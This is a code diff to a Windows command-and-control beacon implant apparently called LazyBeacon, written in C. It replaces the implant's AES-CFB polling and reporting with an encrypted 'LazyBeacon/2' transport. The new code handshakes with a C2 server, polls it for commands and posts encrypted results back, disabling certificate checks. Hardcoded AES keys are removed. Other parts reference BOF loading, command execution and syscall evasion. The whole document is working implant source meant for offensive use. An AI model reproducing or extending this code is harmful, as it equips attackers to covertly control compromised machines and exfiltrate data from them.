@@ -29,6 +29,7 @@
 #include "cJSON.h"
 #include "beacon.h"
 #include "COFFLoader.h"
+#include "lb2.h"
 
 // =================================================================================================
 // BOF OUTPUT CAPTURE (desktop BOF plumbing)
@@ -439,7 +440,6 @@ typedef NTSTATUS (NTAPI *PSECPKG_KERNEL_FUNCTION)(
 
 
 // Clave AES-256 en bytes
-const char* aes_key_hex = "cd93f354c92b523ae99257fb859de8a8e71f639c86e60d3a2bbc90d6762de297";
 
 BYTE aes_key[32];
 
@@ -5263,152 +5263,198 @@ char* exec_cmd(const char* cmd) {
 // C2 Communication & File Download
 // =================================================================================================
 
-// c2.c (replaces the current function)
-char* GetC2Command(const char* host, const char* path) {
-    printf("[*] getc2command...\n");
-    fflush(stdout);
 
-    HINTERNET hSession = WinHttpOpen(
-        USER_AGENT,
-        WINHTTP_ACCESS_TYPE_DEFAULT_PROXY,
-        WINHTTP_NO_PROXY_NAME,
-        WINHTTP_NO_PROXY_BYPASS,
-        0
-    );
-    if (!hSession) {
-        DWORD err = GetLastError();
-        printf("[-] WinHttpOpen failed, Error: %lu\n", err);
-        fflush(stdout);
-        return NULL;
+// LazyBeacon/2 hybrid post-quantum transport (X25519 + ML-KEM-768 + AES-256-GCM).
+typedef struct {
+    unsigned char *data;
+    size_t len;
+    int status;
+} lb2_http_resp_t;
+
+static lb2_client_t g_lb2_client;
+static lb2_session_keys_t g_lb2_keys;
+static lb2_replay_t g_lb2_replay;
+static uint64_t g_lb2_counter = 1;
+static int g_lb2_ready = 0;
+static char g_lb2_session_id[256] = "";
+
+static lb2_http_resp_t lb2_http_request(const char *url, const char *method,
+                                        const unsigned char *body, size_t body_len,
+                                        int with_session) {
+    lb2_http_resp_t out = {0};
+    char host[256] = {0};
+    char path[768] = {0};
+    int port = 443;
+    int secure = 0;
+    const char *host_start = url;
+    if (strncmp(url, "https://", 8) == 0) {
+        host_start = url + 8; port = 443; secure = 1;
+    } else if (strncmp(url, "http://", 7) == 0) {
+        host_start = url + 7; port = 80; secure = 0;
     }
-
-    HINTERNET hConnect = WinHttpConnect(hSession, LC2_HOST, C2_PORT, 0);
-    if (!hConnect) {
-        DWORD err = GetLastError();
-        printf("[-] WinHttpConnect failed, Error: %lu\n", err);
-        WinHttpCloseHandle(hSession);
-        return NULL;
+    const char *path_start = strchr(host_start, '/');
+    const char *port_start = strchr(host_start, ':');
+    if (port_start && (!path_start || port_start < path_start)) {
+        size_t hl = (size_t)(port_start - host_start);
+        if (hl >= sizeof(host)) return out;
+        memcpy(host, host_start, hl); host[hl] = '\0';
+        port = atoi(port_start + 1);
+        if (path_start) { snprintf(path, sizeof(path), "%s", path_start); }
+        else { snprintf(path, sizeof(path), "/"); }
+    } else if (path_start) {
+        size_t hl = (size_t)(path_start - host_start);
+        if (hl >= sizeof(host)) return out;
+        memcpy(host, host_start, hl); host[hl] = '\0';
+        snprintf(path, sizeof(path), "%s", path_start);
+    } else {
+        snprintf(host, sizeof(host), "%s", host_start);
+        snprintf(path, sizeof(path), "/");
     }
-
-    HINTERNET hRequest = WinHttpOpenRequest(
-        hConnect,
-        L"GET",
-        g_lc2_path,
-        NULL,
-        WINHTTP_NO_REFERER,
-        WINHTTP_DEFAULT_ACCEPT_TYPES,
-        WINHTTP_FLAG_SECURE
-    );
-    if (!hRequest) {
-        DWORD err = GetLastError();
-        printf("[-] WinHttpOpenRequest failed, Error: %lu\n", err);
-        WinHttpCloseHandle(hConnect);
-        WinHttpCloseHandle(hSession);
-        return NULL;
+    HINTERNET hSession = WinHttpOpen(USER_AGENT, WINHTTP_ACCESS_TYPE_DEFAULT_PROXY,
+                                     WINHTTP_NO_PROXY_NAME, WINHTTP_NO_PROXY_BYPASS, 0);
+    if (!hSession) return out;
+    WCHAR *whost = UTF8ToWide(host);
+    HINTERNET hConnect = WinHttpConnect(hSession, whost, (INTERNET_PORT)port, 0);
+    free(whost);
+    if (!hConnect) { WinHttpCloseHandle(hSession); return out; }
+    DWORD req_flags = secure ? WINHTTP_FLAG_SECURE : 0;
+    WCHAR *wmethod = UTF8ToWide(method);
+    WCHAR *wpath = UTF8ToWide(path);
+    HINTERNET hRequest = WinHttpOpenRequest(hConnect, wmethod, wpath, NULL,
+                                            WINHTTP_NO_REFERER,
+                                            WINHTTP_DEFAULT_ACCEPT_TYPES, req_flags);
+    free(wmethod); free(wpath);
+    if (!hRequest) { WinHttpCloseHandle(hConnect); WinHttpCloseHandle(hSession); return out; }
+    if (secure) {
+        DWORD flags = SECURITY_FLAG_IGNORE_CERT_CN_INVALID |
+                      SECURITY_FLAG_IGNORE_CERT_DATE_INVALID |
+                      SECURITY_FLAG_IGNORE_UNKNOWN_CA |
+                      SECURITY_FLAG_IGNORE_CERT_WRONG_USAGE;
+        WinHttpSetOption(hRequest, WINHTTP_OPTION_SECURITY_FLAGS, &flags, sizeof(flags));
     }
-
-    // Ignorar errores de certificado
-    DWORD flags = SECURITY_FLAG_IGNORE_CERT_CN_INVALID |
-                  SECURITY_FLAG_IGNORE_CERT_DATE_INVALID |
-                  SECURITY_FLAG_IGNORE_UNKNOWN_CA;
-    if (!WinHttpSetOption(hRequest, WINHTTP_OPTION_SECURITY_FLAGS, &flags, sizeof(flags))) {
-        DWORD err = GetLastError();
-        printf("[-] WinHttpSetOption failed, Error: %lu\n", err);
+    WCHAR headers[768] = L"";
+    if (strcmp(method, "POST") == 0)
+        wcscpy(headers, L"Content-Type: application/octet-stream\r\n");
+    if (with_session && g_lb2_session_id[0]) {
+        WCHAR wsid[256];
+        MultiByteToWideChar(CP_UTF8, 0, g_lb2_session_id, -1, wsid, (int)(sizeof(wsid)/sizeof(WCHAR)));
+        wcscat(headers, L"X-LazyBeacon-Session: ");
+        wcscat(headers, wsid);
+        wcscat(headers, L"\r\n");
     }
-
-    if (!WinHttpSendRequest(hRequest, WINHTTP_NO_ADDITIONAL_HEADERS, 0, WINHTTP_NO_REQUEST_DATA, 0, 0, 0)) {
-        DWORD err = GetLastError();
-        printf("[-] WinHttpSendRequest failed, Error: %lu\n", err);
-        WinHttpCloseHandle(hRequest);
-        WinHttpCloseHandle(hConnect);
-        WinHttpCloseHandle(hSession);
-        return NULL;
+    BOOL sent = WinHttpSendRequest(hRequest,
+        headers[0] ? headers : WINHTTP_NO_ADDITIONAL_HEADERS,
+        headers[0] ? (DWORD)-1 : 0,
+        (LPVOID)body, (DWORD)body_len, (DWORD)body_len, 0);
+    if (!sent || !WinHttpReceiveResponse(hRequest, NULL)) {
+        WinHttpCloseHandle(hRequest); WinHttpCloseHandle(hConnect); WinHttpCloseHandle(hSession);
+        return out;
     }
-
-    if (!WinHttpReceiveResponse(hRequest, NULL)) {
-        DWORD err = GetLastError();
-        printf("[-] WinHttpReceiveResponse failed, Error: %lu\n", err);
-        WinHttpCloseHandle(hRequest);
-        WinHttpCloseHandle(hConnect);
-        WinHttpCloseHandle(hSession);
-        return NULL;
-    }
-
-    char* b64_response = NULL;
-    DWORD totalSize = 0;
-    DWORD bytesRead;
-    char chunk[4096];
-
+    DWORD status = 0; DWORD status_size = sizeof(status);
+    WinHttpQueryHeaders(hRequest, WINHTTP_QUERY_STATUS_CODE | WINHTTP_QUERY_FLAG_NUMBER,
+                        NULL, &status, &status_size, NULL);
+    unsigned char *resp = NULL;
+    size_t total = 0;
+    DWORD got = 0;
+    unsigned char chunk[8192];
     do {
-        if (!WinHttpReadData(hRequest, chunk, sizeof(chunk) - 1, &bytesRead)) {
-            DWORD err = GetLastError();
-            printf("[-] WinHttpReadData failed, Error: %lu\n", err);
-            break;
-        }
-        if (bytesRead == 0) break;
-        char* newBuffer = realloc(b64_response, totalSize + bytesRead + 1);
-        if (!newBuffer) break;
-        b64_response = newBuffer;
-        memcpy(b64_response + totalSize, chunk, bytesRead);
-        totalSize += bytesRead;
-    } while (bytesRead > 0);
-
-    if (b64_response) b64_response[totalSize] = '\0';
-
+        got = 0;
+        if (!WinHttpReadData(hRequest, chunk, sizeof(chunk), &got)) break;
+        if (got == 0) break;
+        unsigned char *next = (unsigned char *)realloc(resp, total + got + 1);
+        if (!next) { free(resp); resp = NULL; total = 0; break; }
+        resp = next;
+        memcpy(resp + total, chunk, got);
+        total += got;
+    } while (got > 0);
     WinHttpCloseHandle(hRequest);
     WinHttpCloseHandle(hConnect);
     WinHttpCloseHandle(hSession);
-    
-    printf("[+] Received %lu bytes (b64): %.*s\n", totalSize, min(totalSize, 64), b64_response);
-    fflush(stdout);
+    if (resp) resp[total] = '\0';
+    out.data = resp;
+    out.len = total;
+    out.status = (int)status;
+    return out;
+}
 
-    if (!b64_response || totalSize == 0) {
-        printf("[-] Empty or no response from C2\n");
-        fflush(stdout);
-        free(b64_response);
-        return NULL;
+static int lb2_ensure_session(void) {
+    if (g_lb2_ready) return 0;
+    if (lb2_client_init(&g_lb2_client) != 0) return -1;
+    const char *hello = NULL; size_t hello_len = 0;
+    if (lb2_client_hello(&g_lb2_client, &hello, &hello_len) != 0 || !hello) return -1;
+    char url[512];
+    snprintf(url, sizeof(url), "%s/api/beacon/handshake", C2_URL);
+    lb2_http_resp_t resp = lb2_http_request(url, "POST", (const unsigned char *)hello, hello_len, 0);
+    if (!resp.data || resp.len == 0) { free(resp.data); return -1; }
+    const char *val = NULL; size_t vlen = 0;
+    if (lb2_json_field((const char *)resp.data, resp.len, "reply_b64", &val, &vlen) != 0 || vlen > 20000) {
+        free(resp.data); return -1;
     }
-
-    printf("[+] Received %lu bytes (b64): %.*s\n", totalSize, min(totalSize, 64), b64_response);
-
-    size_t decoded_len;
-    BYTE* decoded_data = (BYTE*)base64_decode(b64_response, &decoded_len);
-    free(b64_response);
-    if (!decoded_data || decoded_len == 0) {
-        printf("[-] base64_decode failed\n");
-        fflush(stdout);
-        return NULL;
+    char *reply_b64 = (char *)malloc(vlen + 1);
+    if (!reply_b64) { free(resp.data); return -1; }
+    memcpy(reply_b64, val, vlen); reply_b64[vlen] = '\0';
+    val = NULL; vlen = 0;
+    if (lb2_json_field((const char *)resp.data, resp.len, "session_id", &val, &vlen) != 0 ||
+        vlen == 0 || vlen >= sizeof(g_lb2_session_id)) {
+        free(reply_b64); free(resp.data); return -1;
     }
+    memcpy(g_lb2_session_id, val, vlen); g_lb2_session_id[vlen] = '\0';
+    free(resp.data);
+    size_t reply_len = 0;
+    char *reply = base64_decode(reply_b64, &reply_len);
+    free(reply_b64);
+    if (!reply || reply_len == 0) { free(reply); return -1; }
+    int rc = lb2_client_finish(&g_lb2_client, reply, reply_len, &g_lb2_keys);
+    free(reply);
+    if (rc != 0) return -1;
+    lb2_replay_init(&g_lb2_replay);
+    g_lb2_counter = lb2_random_counter();
+    g_lb2_ready = 1;
+    return 0;
+}
 
-    printf("[D] Decoded len: %zu\n", decoded_len);
-    fflush(stdout);
+static char *lb2_get_remote_command(void) {
+    if (lb2_ensure_session() != 0) return NULL;
+    char url[512];
+    snprintf(url, sizeof(url), "%s/api/lazybeacon/poll/%s", C2_URL, g_client_id);
+    lb2_http_resp_t resp = lb2_http_request(url, "GET", NULL, 0, 1);
+    if (!resp.data || resp.len < LB2_HEADER_BYTES + LB2_TAG_BYTES) { free(resp.data); return NULL; }
+    size_t cap = resp.len + 1;
+    char *plain = (char *)malloc(cap);
+    if (!plain) { free(resp.data); return NULL; }
+    size_t plen = 0;
+    int rc = lb2_open(&g_lb2_keys, 1, resp.data, resp.len, NULL, 0, &g_lb2_replay,
+                      (unsigned char *)plain, cap, &plen);
+    free(resp.data);
+    if (rc != 0) { free(plain); g_lb2_ready = 0; return NULL; }
+    plain[plen] = '\0';
+    if (plen == 0) { free(plain); return NULL; }
+    return plain;
+}
 
-    if (!DecryptPacket(decoded_data, (DWORD*)&decoded_len)) {
-        printf("[-] DecryptPacket failed\n");
-        fflush(stdout);
-        free(decoded_data);
-        return NULL;
+static int lb2_send_report(const char *json_str) {
+    if (!json_str || lb2_ensure_session() != 0) return -1;
+    size_t jl = strlen(json_str);
+    size_t cap = jl + 128;
+    unsigned char *sealed = (unsigned char *)malloc(cap);
+    size_t slen = 0;
+    if (!sealed || lb2_seal(&g_lb2_keys, 0, g_lb2_counter++, (const unsigned char *)json_str,
+                            jl, NULL, 0, sealed, cap, &slen) != 0) {
+        free(sealed); return -1;
     }
+    char url[512];
+    snprintf(url, sizeof(url), "%s/api/lazybeacon/report/%s", C2_URL, g_client_id);
+    lb2_http_resp_t resp = lb2_http_request(url, "POST", sealed, slen, 1);
+    int ok = (resp.status == 200) ? 0 : -1;
+    free(resp.data);
+    free(sealed);
+    return ok;
+}
 
-    for (int i = 0; i < decoded_len; i++) {
-        if (decoded_data[i] == '\0') {
-            printf("[-] Null byte in middle of command at pos %d\n", i);
-            fflush(stdout);
-            free(decoded_data);
-            return NULL;
-        }
-    }
-
-    char* command = (char*)malloc(decoded_len + 1);
-    if (command) {
-        memcpy(command, decoded_data, decoded_len);
-        command[decoded_len] = '\0';
-        printf("[+] Decrypted command: '%s'\n", command);
-        fflush(stdout);
-    }
-    free(decoded_data);
-
-    return command;
+char* GetC2Command(const char* host, const char* path) {
+    (void)host;
+    (void)path;
+    return lb2_get_remote_command();
 }
 
 unsigned char* DownloadToBuffer(const char* url, DWORD* fileSize) {
@@ -5537,61 +5583,8 @@ BOOL DownloadFromURL(const char* url, const char* filepath) {
 
 
 char* encrypt_data(const char* data) {
-    if (!data) return NULL;
-
-    int data_len = strlen(data);
-    BYTE* iv = malloc(16);
-    BYTE* encrypted_data = malloc(16 + data_len);
-    if (!iv || !encrypted_data) {
-        if (iv) free(iv);
-        if (encrypted_data) free(encrypted_data);
-        return NULL;
-    }
-
-    // Generar IV aleatorio
-    HCRYPTPROV hProv;
-    if (!CryptAcquireContext(&hProv, NULL, NULL, PROV_RSA_AES, CRYPT_VERIFYCONTEXT)) {
-        free(iv);
-        free(encrypted_data);
-        return NULL;
-    }
-    CryptGenRandom(hProv, 16, iv);
-    CryptReleaseContext(hProv, 0);
-
-    // Copiar IV + data
-    memcpy(encrypted_data, iv, 16);
-    memcpy(encrypted_data + 16, data, data_len);
-
-    // Inicializar AES
-    struct AES_ctx ctx;
-    AES_init_ctx(&ctx, aes_key);
-
-    // CFB 128-bit: cifrar en bloques de 16 bytes
-    BYTE feedback[16];
-    memcpy(feedback, iv, 16);
-
-    for (int i = 0; i < data_len; i += 16) {
-        BYTE block[16];
-        int block_size = (data_len - i < 16) ? (data_len - i) : 16;
-
-        // Cifrar el feedback para obtener keystream
-        memcpy(block, feedback, 16);
-        AES_ECB_encrypt(&ctx, block);
-
-        // XOR con el plaintext
-        for (int j = 0; j < block_size; j++) {
-            encrypted_data[16 + i + j] ^= block[j];
-        }
-
-        // Actualizar feedback con el ciphertext (16 bytes)
-        memcpy(feedback, &encrypted_data[16 + i], 16);
-    }
-
-    // Codificar en Base64
-    char* b64 = base64_encode(encrypted_data, 16 + data_len);
-    free(iv);
-    free(encrypted_data);
-    return b64;
+    (void)data;
+    return NULL;
 }
 
 BOOL isValidUUID(const char* uuid) {
@@ -6434,17 +6427,8 @@ send_response:
     }
 
     
-    char url[512];
-    snprintf(url, sizeof(url), "%s%s%s", C2_URL, MALEABLE, g_client_id);
-
-    char *encrypted = encrypt_data(json_str);
-    if (encrypted) {
-        printf("[+] before retry_http_request if encrypted\n");
-        fflush(stdout);
-        retry_http_request(url, "POST", encrypted, MAX_RETRIES);
-        free(encrypted);
-    } else {
-        printf("[-] Encryption failed\n");
+    if (lb2_send_report(json_str) != 0) {
+        printf("[-] LazyBeacon/2 report failed\n");
         fflush(stdout);
     }
 
@@ -6469,7 +6453,6 @@ int main() {
         printf("[-] LZ_SYSCALL_ORIGIN: unknown mode '%s' (auto|tprtdll|ntdll)\n", origin_env);
         fflush(stdout);
     }
-    hex_to_bytes(aes_key_hex, aes_key, 32);
     init_client_id();
     printf("[D] runtime client id: %s (path: %s)\n", g_client_id, g_c2_path);
     fflush(stdout);
@@ -6498,15 +6481,6 @@ int main() {
     }
 
     // Inicializar contexto AES
-    PacketEncryptionContext* encryptionCtx = init_aes_context(
-        "36870130f03bf0bba5c8ed1d3e27117891ab415c5ea6cdbcb8731ef8fc218124"
-    );
-    printf("[D] AES Key: ");
-    for (int i = 0; i < 32; i++) {
-        printf("%02x ", aes_key[i]);
-    }
-    printf("\n");
-    fflush(stdout);
     // Inicializar ruta actual
     char pwd[MAX_PATH];
     if (GetCurrentDirectoryA(MAX_PATH, pwd)) {
